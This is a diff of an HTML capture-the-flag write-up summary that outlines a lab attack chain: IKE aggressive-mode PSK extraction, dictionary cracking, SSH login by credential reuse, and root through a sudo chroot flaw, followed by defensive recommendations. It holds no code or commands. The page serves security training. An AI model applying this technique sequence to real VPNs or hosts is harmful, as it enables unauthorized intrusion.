+<li><strong>System Enumeration:</strong> Ran LinPEAS to identify privilege escalation vectors</li>
+<li><strong>Sudo Exploitation:</strong> Exploited CVE-2025-32463 for root access</li>
+</ol>
+<p><strong>Flags Captured:</strong></p>
+<div class="flag-container">
+<strong>🚩 User Flag: 72ca3e6bb548d8f5b4b473a9a1a3790c</strong><br/>
+<strong>🚩 Root Flag: ba620c13e51a134a10db4a468393578b</strong>
+</div>
+<p><strong>Technical Skills Demonstrated:</strong></p>
+<ul>
+<li>TCP and UDP port scanning with Nmap</li>
+<li>VPN protocol enumeration (IKE/IPSec)</li>
+<li>IKE aggressive mode exploitation</li>
+<li>Pre-Shared Key extraction and analysis</li>
+<li>PSK cracking using dictionary attacks</li>
+<li>SSH authentication and enumeration</li>
+<li>Automated privilege escalation enumeration (LinPEAS)</li>
+<li>CVE research and exploitation</li>
+<li>Sudo vulnerability exploitation</li>
+</ul>
+<p><strong>Vulnerabilities Identified:</strong></p>
+<ul>
+<li><strong>IKE Aggressive Mode:</strong> Exposes PSK hash for offline cracking</li>
+<li><strong>Weak Pre-Shared Key:</strong> Found in common wordlists</li>
+<li><strong>Credential Reuse:</strong> VPN PSK used as system password</li>
+<li><strong>CVE-2025-32463:</strong> Sudo chroot privilege escalation</li>
+<li><strong>Outdated Software:</strong> Vulnerable sudo version not patched</li>
+</ul>
+<p><strong>Defensive Recommendations:</strong></p>
+<ul>
+<li><strong>Disable IKE Aggressive Mode:</strong> Use Main Mode for better security</li>
+<li><strong>Strong PSK Generation:</strong> Use long, random Pre-Shared Keys</li>
+<li><strong>Certificate-Based Authentication:</strong> Prefer certificates over PSKs</li>
+<li><strong>Avoid Credential Reuse:</strong> Never reuse VPN PSKs as system passwords</li>
+<li><strong>Regular Patching:</strong> Keep sudo and all system packages updated</li>
+<li><strong>Network Segmentation:</strong> Isolate VPN services from critical systems</li>
+<li><strong>Monitoring:</strong> Log and alert on VPN authentication attempts</li>
+<li><strong>Password Policy:</strong> Enforce strong password requirements</li>
+</ul>
+<p><strong>Tools and Techniques Used:</strong></p>
+<ul>
+<li><strong>Nmap:</strong> TCP/UDP scanning and service detection</li>
+<li><strong>ike-scan:</strong> IKE aggressive mode enumeration and PSK extraction</li>
+<li><strong>psk-crack:</strong> Pre-Shared Key dictionary attacks</li>
+<li><strong>SSH:</strong> Remote system access</li>
+<li><strong>LinPEAS:</strong> Automated privilege escalation enumeration</li>
+<li><strong>CVE Exploit:</strong> Public sudo vulnerability exploit</li>
+</ul>
+<p><strong>Real-World Implications:</strong></p>
+<ul>
+<li>VPN misconfigurations are common in enterprise environments</li>
+<li>IKE aggressive mode is still widely used despite security risks</li>
+<li>Weak Pre-Shared Keys compromise entire VPN infrastructure</li>
+<li>Credential reuse multiplies the impact of single compromises</li>
+<li>Sudo vulnerabilities affect millions of Linux systems</li>
+<li>Timely patching is critical for preventing exploitation</li>
+</ul>
+<p><strong>VPN Security Best Practices:</strong></p>
+<ul>
+<li>Always use IKE Main Mode instead of Aggressive Mode</li>
+<li>Implement certificate-based authentication (X.509)</li>
+<li>Use Perfect Forward Secrecy (PFS)</li>
+<li>Regularly rotate Pre-Shared Keys</li>
+<li>Monitor VPN logs for suspicious activity</li>
+<li>Implement multi-factor authentication</li>
+<li>Use strong encryption algorithms (AES-256, SHA-256+)</li>
+<li>Avoid weak Diffie-Hellman groups (use Group 14+)</li>
+</ul>
+</div>
+</section>
+</article>
+</main></div>
 
-        <section id="summary">
-          <h2>Challenge Summary</h2>
-          
-          <div class="level-solution">
-            <h3>Complete Attack Chain</h3>
-            <p><strong>Full Exploitation Path:</strong></p>
-            
-            <ol>
-              <li><strong>TCP Reconnaissance:</strong> Discovered SSH service with multiple authentication methods</li>
-              <li><strong>UDP Scanning:</strong> Identified IKE/IPSec service on port 500</li>
-              <li><strong>IKE Enumeration:</strong> Discovered aggressive mode enabled with user identity leak</li>
-              <li><strong>PSK Extraction:</strong> Captured Pre-Shared Key hash using ike-scan</li>
-              <li><strong>Credential Cracking:</strong> Successfully cracked PSK using dictionary attack</li>
-              <li><strong>SSH Access:</strong> Used cracked credentials to authenticate via SSH</li>
-              <li><strong>System Enumeration:</strong> Ran LinPEAS to identify privilege escalation vectors</li>
-              <li><strong>Sudo Exploitation:</strong> Exploited CVE-2025-32463 for root access</li>
-            </ol>
-            
-            <p><strong>Flags Captured:</strong></p>
-            <div class="flag-container">
-              <strong>🚩 User Flag: 72ca3e6bb548d8f5b4b473a9a1a3790c</strong><br>
-              <strong>🚩 Root Flag: ba620c13e51a134a10db4a468393578b</strong>
-            </div>
-            
-            <p><strong>Technical Skills Demonstrated:</strong></p>
-            <ul>
-              <li>TCP and UDP port scanning with Nmap</li>
-              <li>VPN protocol enumeration (IKE/IPSec)</li>
-              <li>IKE aggressive mode exploitation</li>
-              <li>Pre-Shared Key extraction and analysis</li>
-              <li>PSK cracking using dictionary attacks</li>
-              <li>SSH authentication and enumeration</li>
-              <li>Automated privilege escalation enumeration (LinPEAS)</li>
-              <li>CVE research and exploitation</li>
-              <li>Sudo vulnerability exploitation</li>
-            </ul>
-            
-            <p><strong>Vulnerabilities Identified:</strong></p>
-            <ul>
-              <li><strong>IKE Aggressive Mode:</strong> Exposes PSK hash for offline cracking</li>
-              <li><strong>Weak Pre-Shared Key:</strong> Found in common wordlists</li>
-              <li><strong>Credential Reuse:</strong> VPN PSK used as system password</li>
-              <li><strong>CVE-2025-32463:</strong> Sudo chroot privilege escalation</li>
-              <li><strong>Outdated Software:</strong> Vulnerable sudo version not patched</li>
-            </ul>
-            
-            <p><strong>Defensive Recommendations:</strong></p>
-            <ul>
-              <li><strong>Disable IKE Aggressive Mode:</strong> Use Main Mode for better security</li>
-              <li><strong>Strong PSK Generation:</strong> Use long, random Pre-Shared Keys</li>
-              <li><strong>Certificate-Based Authentication:</strong> Prefer certificates over PSKs</li>
-              <li><strong>Avoid Credential Reuse:</strong> Never reuse VPN PSKs as system passwords</li>
-              <li><strong>Regular Patching:</strong> Keep sudo and all system packages updated</li>
-              <li><strong>Network Segmentation:</strong> Isolate VPN services from critical systems</li>
-              <li><strong>Monitoring:</strong> Log and alert on VPN authentication attempts</li>
-              <li><strong>Password Policy:</strong> Enforce strong password requirements</li>
-            </ul>
-            
-            <p><strong>Tools and Techniques Used:</strong></p>
-            <ul>
-              <li><strong>Nmap:</strong> TCP/UDP scanning and service detection</li>
-              <li><strong>ike-scan:</strong> IKE aggressive mode enumeration and PSK extraction</li>
-              <li><strong>psk-crack:</strong> Pre-Shared Key dictionary attacks</li>
-              <li><strong>SSH:</strong> Remote system access</li>
-              <li><strong>LinPEAS:</strong> Automated privilege escalation enumeration</li>
-              <li><strong>CVE Exploit:</strong> Public sudo vulnerability exploit</li>
-            </ul>
-            
-            <p><strong>Real-World Implications:</strong></p>
-            <ul>
-              <li>VPN misconfigurations are common in enterprise environments</li>
-              <li>IKE aggressive mode is still widely used despite security risks</li>
-              <li>Weak Pre-Shared Keys compromise entire VPN infrastructure</li>
-              <li>Credential reuse multiplies the impact of single compromises</li>
-              <li>Sudo vulnerabilities affect millions of Linux systems</li>
-              <li>Timely patching is critical for preventing exploitation</li>
-            </ul>
-            
-            <p><strong>VPN Security Best Practices:</strong></p>
-            <ul>
-              <li>Always use IKE Main Mode instead of Aggressive Mode</li>
-              <li>Implement certificate-based authentication (X.509)</li>
-              <li>Use Perfect Forward Secrecy (PFS)</li>
-              <li>Regularly rotate Pre-Shared Keys</li>
-              <li>Monitor VPN logs for suspicious activity</li>
-              <li>Implement multi-factor authentication</li>
-              <li>Use strong encryption algorithms (AES-256, SHA-256+)</li>
-              <li>Avoid weak Diffie-Hellman groups (use Group 14+)</li>
-            </ul>
-          </div>
-        </section>
-      </article>
-      
-    </main>
-
-    <footer>
-      <p>
-        Created by <a href="https://www.linkedin.com/in/justin-tom-van-den-hurk/" target="_blank" rel="noopener noreferrer">Justin Van Den Hurk</a>
+<footer>
+<p>
+        Created by <a href="https://www.linkedin.com/in/justin-tom-van-den-hurk/" rel="noopener noreferrer" target="_blank">Justin Van Den Hurk</a>
         • 
-        <a href="https://github.com/jvandenhurk" target="_blank" rel="noopener noreferrer">View on GitHub</a>
-      </p>
-      <p class="text-muted">Last updated: October 2025</p>
-      <a class="backtotop" href="#">Back to top</a>
-    </footer>
-  </div>
-</body>
+        <a href="https://github.com/jvandenhurk" rel="noopener noreferrer" target="_blank">View on GitHub</a>
+</p>
+<p class="text-muted">Last updated: October 2025</p>
+<a class="backtotop" href="#top">Back to top</a>
+</footer>
+</div>
+<script defer="" src="../assets/scripts.js"></script></body>
 </html>
